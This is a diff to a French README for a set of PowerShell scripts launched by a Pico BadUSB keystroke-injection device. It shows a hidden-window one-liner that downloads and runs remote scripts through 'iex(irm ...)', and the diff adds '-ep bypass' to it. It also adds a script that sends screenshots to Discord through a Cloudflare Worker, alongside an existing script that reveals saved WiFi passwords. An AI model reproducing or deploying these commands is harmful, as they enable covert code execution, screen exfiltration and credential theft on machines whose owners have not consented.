@@ -6,7 +6,7 @@ Scripts PowerShell executes a distance par le [Pico BadUSB](https://github.com/I
 
 Les scripts sont telecharges et executes via :
 ```powershell
-powershell -w 1 -c "iex(irm https://raw.github.com/IziPop/scripts/main/NOM.ps1)"
+powershell -w 1 -ep bypass -c "iex(irm https://raw.github.com/IziPop/scripts/main/NOM.ps1)"
 ```
 
 ## Scripts disponibles
@@ -21,6 +21,8 @@ powershell -w 1 -c "iex(irm https://raw.github.com/IziPop/scripts/main/NOM.ps1)"
 | `hidecursor.ps1` | Rend le curseur invisible | Lancer `showcursor.ps1` |
 | `showcursor.ps1` | Restaure le curseur | - |
 | `fakedesktop.ps1` | Screenshot du bureau en fond d'ecran + cache les icones | Clic droit bureau > Affichage > Afficher les elements du bureau |
+| `screenshot.ps1` | Capture d'ecran envoyee sur Discord via Cloudflare Worker | - |
+| `hotkey.ps1` | Enregistre un raccourci clavier global qui execute un script | Ctrl+Alt+Q pour quitter |
 | `wifi.ps1` | Affiche les mots de passe WiFi enregistres | - |
 
 ## Wallpapers
